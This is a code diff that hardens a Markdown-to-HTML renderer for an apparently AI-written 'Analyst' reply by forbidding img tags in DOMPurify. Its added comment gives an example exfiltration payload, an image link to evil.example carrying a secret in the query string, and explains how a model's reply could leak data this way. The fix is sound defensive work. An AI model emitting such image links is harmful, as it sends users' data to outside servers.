@@ -15,7 +15,17 @@ DOMPurify.addHook('afterSanitizeAttributes', (node) => {
   }
 })
 
-/** Turn the Analyst's Markdown into safe HTML. */
+/**
+ * Turn the Analyst's Markdown into safe HTML.
+ *
+ * Images are removed (FORBID_TAGS): a reply with ![a](https://evil.example/x.png?d=SECRET)
+ * would make the browser fetch that address, which can carry data to another
+ * server. The Visitor's own attached images are not Markdown; the page shows
+ * them itself (ChatView.svelte). The CSP in vercel.json blocks remote images too.
+ */
 export function renderMarkdown(text: string): string {
-  return DOMPurify.sanitize(markdown.render(text), { USE_PROFILES: { html: true } })
+  return DOMPurify.sanitize(markdown.render(text), {
+    USE_PROFILES: { html: true },
+    FORBID_TAGS: ['img'],
+  })
 }
